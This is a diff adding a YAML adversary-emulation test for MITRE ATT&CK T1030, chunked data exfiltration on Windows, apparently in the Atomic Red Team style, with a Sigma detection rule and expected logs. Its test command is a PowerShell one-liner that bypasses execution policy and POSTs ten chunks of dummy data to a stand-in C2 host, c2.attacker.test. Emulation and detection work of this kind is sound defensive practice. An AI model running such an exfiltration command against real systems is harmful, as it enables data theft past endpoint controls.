@@ -1,0 +1,26 @@
+id: T1030
+name: Data Transfer Size Limits
+tactic: exfiltration
+platform: windows
+risk_level: High
+description: 'Atomic Red Team test: Data Transfer Size Limits. MITRE ATT&CK T1030 - Exfiltration.'
+mitre_attack:
+  tactic: Exfiltration
+  tactic_id: TA0010
+  technique: Data Transfer Size Limits
+  subtechnique: null
+atomic_tests:
+- name: Data Transfer Size Limits
+  command: powershell -ep bypass -c "$d=[byte[]]::new(1024); for($i=0;$i -lt 10;$i++){Invoke-WebRequest -Uri 'https://c2.attacker.test/upload' -Method POST -Body $d}"
+  cleanup: null
+  elevation_required: false
+  supported_platforms:
+  - windows
+detection:
+  sigma_rule: "title: Data Transfer Size Limits\nlogsource:\n  category: process_creation\n  product: windows\ndetection:\n  selection:\n    Image|endswith: '\\powershell.exe'\n    CommandLine|contains:\
+    \ 'Invoke-WebRequest.*POST'\n  condition: selection\n"
+  expected_logs:
+  - source: Security
+    event_id: 4688
+    description: Process creation event for Data Transfer Size Limits
+demo_output: 10 chunks of 1KB sent to c2.attacker.test - chunked exfiltration test
